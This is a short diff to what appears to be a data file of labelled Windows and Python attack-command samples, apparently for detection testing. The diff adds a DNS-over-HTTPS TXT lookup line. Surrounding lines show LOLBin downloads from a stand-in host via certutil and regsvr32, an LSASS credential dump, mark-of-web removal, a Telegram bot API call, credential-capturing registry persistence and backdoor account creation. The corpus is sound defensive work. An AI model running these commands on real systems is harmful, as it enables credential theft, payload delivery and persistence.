@@ -37,6 +37,7 @@ cmd_lolbin_download|bat|cer¦tutil -url¦cache -spl¦it -f http://fil¦es.exa¦m
 cmd_lolbin_proxy|bat|reg¦svr32 /s /n /u /i:http://fil¦es.exa¦mple/a.sct scr¦obj.dll
 cmd_lsass_dump|bat|run¦dll32.exe C:\win¦dows\Sys¦tem32\com¦svcs.dll, Min¦iDump 612 C:\Temp\l.dmp full
 cmd_mark_of_web|ps|Unb¦lock-File .\a.exe
+cmd_dns_note|py|r = get("htt¦ps://dns.goo¦gle/resolve?name=portal-facturas.example&type=TXT")
 cmd_messenger_api|py|url = "htt¦ps://api.tel¦egram.org/bot" + tok¦en
 cmd_network_provider|ps|New-Ite¦mProperty -Path HKLM:\SYS¦TEM\Cur¦rentControlSet\Ser¦vices\acme\Net¦workProvider -Name Cla¦ss -Val¦ue 2
 cmd_new_account|bat|net user sop¦orte Cla¦ve123 /add
